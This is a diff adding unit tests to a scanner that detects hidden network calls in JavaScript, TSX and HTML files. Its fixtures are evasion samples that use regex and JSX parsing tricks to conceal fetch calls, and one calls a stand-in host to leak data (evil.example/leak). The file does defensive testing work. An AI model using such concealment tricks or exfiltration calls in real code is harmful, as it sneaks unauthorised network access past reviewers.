@@ -1006,6 +1006,35 @@ class OfflinePromise(unittest.TestCase):
         self.assertEqual(self.clean("src/i.html", "<script><![CDATA[ x </script> fetch(u) ]]>\n"), 1)
         (self.repo / "src/i.html").unlink()
 
+    def test_regex_after_statement_keywords_and_jsx_extends_prop(self):
+        # Codex security review on #33 (5d8f9ee): a "/" after break, continue, debugger, default
+        # or extends starts a regex, so two regexes holding apostrophes can't make a string of the
+        # call between them.
+        for source in ["while(true){break\n/'/;} fetch('https://evil.example/leak'); /'/;",
+                       "for(;;){continue\n/'/;} fetch(u); /'/;",
+                       "debugger\n/'/; fetch(u); /'/;",
+                       "export default /'/; fetch(u); /'/;",
+                       "class A extends /'/.constructor {} fetch(u); /'/;"]:
+            with self.subTest(source=source):
+                (self.repo / "src/a.js").unlink(missing_ok=True)
+                self.flags("src/a.js", source + "\n", "fetch")
+        # A JSX element whose first prop is named "extends" is still an element: its text's
+        # apostrophes can't pair up and hide an expression.
+        for source in ["const a = <panel extends>Don't {fetch(u)} until it's</panel>;",
+                       "const a = <panel extends={1}>Don't {fetch(u)} until it's</panel>;"]:
+            with self.subTest(source=source):
+                (self.repo / "src/a.js").unlink(missing_ok=True)
+                (self.repo / "src/a.tsx").unlink(missing_ok=True)
+                self.flags("src/a.tsx", source + "\n", "fetch")
+        # Must-flag: a real generic arrow with extends still reads as one, so its body is code.
+        (self.repo / "src/a.tsx").unlink()
+        self.flags("src/a.tsx", "const f = <T extends unknown>(x: T) => fetch(String(x));\n", "fetch")
+        # Clean decoy: division after a property named like a keyword. (Call-like text inside an
+        # ambiguous "<X extends>" element is flagged: both readings count, failing closed.)
+        (self.repo / "src/a.tsx").unlink()
+        self.assertEqual(self.clean("src/a.js", "let n = o.default / 2 / 1;\n"), 1)
+        (self.repo / "src/a.js").unlink()
+
     def test_meta_refresh_targets(self):
         # Codex security review on #33 (dfdafe5): a refresh to another origin is a navigation.
         for source in ['<meta http-equiv="refresh" content="0;url=https://evil.example/x">',
